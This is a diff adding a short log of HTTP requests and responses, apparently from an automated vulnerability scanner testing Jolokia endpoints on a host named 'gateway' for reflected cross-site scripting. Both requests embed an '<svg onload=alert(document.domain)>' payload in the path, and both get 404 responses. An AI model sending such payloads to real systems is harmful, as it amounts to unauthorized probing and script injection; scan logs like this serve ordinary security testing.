@@ -1,0 +1,40 @@
+[cluster-a46f3a1cb4d75392b0138fc80691dd4d3126cef69ba8ec47e7505c06abb0b0b8] Dumped HTTP request for http://gateway:8080/api/jolokia/read<svg+onload=alert(document.domain)>?mimeType=text/html
+
+
+GET /api/jolokia/read%3Csvg%20onload=alert%28document.domain%29%3E?mimeType=text/html HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Ubuntu; Linux x86_64; rv:121.0) Gecko/20100101 Firefox/121.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-a46f3a1cb4d75392b0138fc80691dd4d3126cef69ba8ec47e7505c06abb0b0b8] Dumped HTTP response http://gateway:8080/api/jolokia/read<svg+onload=alert(document.domain)>?mimeType=text/html
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 192
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:06.589+00:00","path":"/api/jolokia/read%3Csvg%20onload=alert%28document.domain%29%3E","status":404,"error":"Not Found","message":null,"requestId":"f0a0d2ca-351"}
+[cluster-a46f3a1cb4d75392b0138fc80691dd4d3126cef69ba8ec47e7505c06abb0b0b8] Dumped HTTP request for http://gateway:8080/jolokia/read<svg+onload=alert(document.domain)>?mimeType=text/html
+
+
+GET /jolokia/read%3Csvg%20onload=alert%28document.domain%29%3E?mimeType=text/html HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/56.0.2924.87 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-a46f3a1cb4d75392b0138fc80691dd4d3126cef69ba8ec47e7505c06abb0b0b8] Dumped HTTP response http://gateway:8080/jolokia/read<svg+onload=alert(document.domain)>?mimeType=text/html
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 188
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:06.593+00:00","path":"/jolokia/read%3Csvg%20onload=alert%28document.domain%29%3E","status":404,"error":"Not Found","message":null,"requestId":"08bc2b7a-352"}
